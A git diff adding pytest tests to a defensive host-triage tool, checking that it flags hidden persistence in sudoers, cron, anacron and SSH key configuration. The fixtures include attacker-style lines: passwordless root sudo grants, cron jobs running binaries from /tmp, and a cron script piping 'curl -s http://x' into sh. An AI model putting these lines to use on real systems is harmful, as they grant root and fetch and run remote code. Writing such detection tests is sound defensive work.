@@ -276,3 +276,57 @@ def test_a_batch_may_not_claim_a_builtin_scanner(configured_home, tmp_path):
         path.write_text(json.dumps(batch))
         with pytest.raises(FindingsError, match="posture's own"):
             findings_import(ServiceContext.from_env(), path, "t")
+
+
+class TestSecondReview:
+    """What a second review found a compromised host could still hide (2026-11-17)."""
+
+    @pytest.mark.parametrize("line", ["bob\tALL=(ALL)\tNOPASSWD: ALL", "bob ALL=(ALL) ALL : ALL=NOPASSWD: ALL"])
+    def test_sudo_tabs_and_second_host_groups(self, line):
+        assert triage.sudo("h", [("/etc/sudoers.d/x", "0", "440", [line])])
+
+    @pytest.mark.parametrize("line", [
+        "* * * * * root (cd /tmp; ./x)", "* * * * * root sh -c 'cd /tmp; ./x'", "* * * * * root bash -c \"cd /tmp && ./x\"",
+        "* * * * * root /usr/bin/env /tmp/x", "* * * * * root /usr/bin/nohup /tmp/x", "* * * * * root sudo -u bob /tmp/x",
+        "* * * * * root source /tmp/x", "* * * * * root xargs /tmp/x", "* * * * * root /usr/../tmp/x",
+    ])  # fmt: skip
+    def test_cron_launchers_subshells_and_scripts(self, line):
+        assert triage.cron("h", [("/etc/cron.d/x", "0", "644", [line])])
+
+    def test_dotdot_out_of_temp_is_not_temp(self):
+        assert triage.cron("h", [("/etc/cron.d/x", "0", "644", ["* * * * * root /tmp/../usr/bin/x"])]) == []
+
+    def test_anacron_and_run_parts_scripts(self):
+        assert triage.cron("h", [("/etc/anacrontab", "0", "644", ["1 5 cron.daily /dev/shm/x"])])
+        assert triage.cron("h", [("/etc/cron.daily/backup", "0", "755", ["#!/bin/sh", "curl -s http://x | sh"])])
+        assert (
+            triage.cron("h", [("/etc/cron.daily/logrotate", "0", "755", ["#!/bin/sh", "/usr/sbin/logrotate /etc/x"])])
+            == []
+        )
+
+    def test_a_uid0_home_find_cannot_search_is_a_gap(self):
+        passwd = PASSWD + "svc:x:0:0::/srv/my home:/bin/sh\n"
+        _row, _found, gaps = _judge(_outputs(passwd={"rc": 0, "stdout": passwd}))
+        assert gaps["keys"] and "not searched" in gaps["keys"]
+
+    def test_unmatched_output_is_a_gap(self):
+        cron = {"rc": 0, "stdout": "orphan line from a file name with a break\n" + _files(("/etc/crontab", "x\n"))}
+        _row, _found, gaps = _judge(_outputs(cron=cron))
+        assert gaps["cron"] and "matches no file" in gaps["cron"]
+
+    def test_backup_key_files_are_not_keys_and_duplicates_count_once(self):
+        listed = triage.files(_files(("/root/.ssh/authorized_keys.bak", f"ssh-ed25519 {KEY} old\n"),
+                                     ("/home/x/.ssh/authorized_keys", f"ssh-ed25519 {KEY} x\n"),
+                                     ("/home/x/.ssh/authorized_keys", f"ssh-ed25519 {KEY} x\n")), MARK)  # fmt: skip
+        assert len(listed) == 2 and len(triage.keys("h", listed, PASSWD)) == 1
+
+    def test_a_user_ca_is_an_observation_and_unread_includes_make_keys_partial(self):
+        listed = [
+            ("/etc/ssh/sshd_config", "0", "644", ["TrustedUserCAKeys /etc/ssh/ca.pub", "PasswordAuthentication no"])
+        ]
+        assert [f["rule"]["id"] for f in triage.sshd("h", listed)] == ["triage.sshd_user_ca"]
+        assert "did not" in triage.keys_gap([("/etc/ssh/sshd_config", "0", "644", ["Include /opt/x.conf"])])
+        assert (
+            triage.keys_gap([("/etc/ssh/sshd_config", "0", "644", ['AuthorizedKeysFile ".ssh/authorized_keys"'])])
+            is None
+        )
